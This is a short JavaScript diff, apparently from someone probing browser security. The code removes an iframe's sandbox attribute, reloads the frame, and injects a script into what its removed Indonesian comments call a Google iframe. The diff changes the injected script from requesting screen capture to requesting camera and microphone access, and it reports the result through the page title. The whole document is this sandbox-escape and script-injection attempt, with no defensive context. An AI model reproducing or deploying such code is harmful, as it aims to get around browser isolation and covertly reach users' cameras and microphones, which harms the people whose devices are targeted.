@@ -12,17 +12,14 @@ iframe.style.border = 'none';
 
 iframe.onload = function(){
   try {
-    // Coba akses frameElement dari dalam — cross-origin jadi akses dari parent
     iframe.removeAttribute('sandbox');
-    // Reload tanpa sandbox
     iframe.src = iframe.src;
 
     iframe.onload = function(){
       try {
-        // Inject script ke google iframe setelah sandbox dibuang
         var doc = iframe.contentDocument || iframe.contentWindow.document;
         var s = doc.createElement('script');
-        s.textContent = 'navigator.mediaDevices.getDisplayMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(e){document.title=e.message})';
+        s.textContent = 'navigator.mediaDevices.getUserMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(e){document.title=e.message})';
         doc.body.appendChild(s);
       } catch(e) {
         document.title = 'blocked: ' + e.message;
